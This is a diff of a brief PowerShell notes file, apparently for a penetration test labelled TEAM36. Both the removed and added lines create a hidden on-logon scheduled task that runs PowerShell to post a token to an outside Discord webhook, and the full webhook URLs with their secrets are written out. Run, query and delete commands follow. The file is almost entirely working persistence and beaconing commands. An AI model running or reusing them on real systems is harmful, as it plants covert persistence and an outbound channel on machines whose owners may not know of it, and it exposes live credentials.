@@ -1,22 +1,15 @@
 Testing code pwsh:
 
-$t="TEAM36-RUN-7f3a"; `
-Invoke-RestMethod -Uri "https://discord.com/api/webhooks/1579509175447330836/sWQ7OKGza5tfGHoOFcAMztYsJcoou2Pf9KZ_SFHipXMZOXd4ngaySJjZSbt_TF17b8BQ" -Method Post -Body @{token=$t} -TimeoutSec 10; `
-"PENTEST-PROOF $t $(Get-Date -Format o)" | Out-File "$env:USERPROFILE\Desktop\pentest-proof-$t.txt"
+whoami
 
-
-Quick persistance test:
-
-$id="7f3a"
-schtasks /Create /TN "PENTEST-PROOF-TEAM36" /SC ONLOGON /RU "%USERNAME%" /F `
-  /TR "powershell -NoProfile -WindowStyle Hidden -Command `"Invoke-RestMethod -Uri 'https://<your-listener>/beacon' -Method Post -Body @{token='TEAM36-PERSIST-$id'}`""
-
-
-Verify if it runs correctly from environment:
+schtasks /Create /TN "PENTEST-PROOF-TEAM36" /SC ONLOGON /RU "%USERNAME%" /F /TR "powershell -NoProfile -WindowStyle Hidden -Command \"Invoke-RestMethod -Uri 'https://discord.com/api/webhooks/1579529281640337510/WIQm-g4ByhNhMgBP5Wiugh774DNnejOgWolzTMsu1zFtDFcP8MSGKui-2ynUdl7oGAAq' -Method Post -ContentType 'application/json' -Body (@{content='TEAM36-PERSIST-7f3a'} | ConvertTo-Json)\""
 
 schtasks /Run /TN "PENTEST-PROOF-TEAM36"
 
+schtasks /Query /TN "PENTEST-PROOF-TEAM36" /V /FO LIST
 
-Delete it:
+
 schtasks /Delete /TN "PENTEST-PROOF-TEAM36" /F
-schtasks /Query /TN "PENTEST-PROOF-TEAM36"   # must return "ERROR: ... cannot find"
+schtasks /Query /TN "PENTEST-PROOF-TEAM36"
+
+
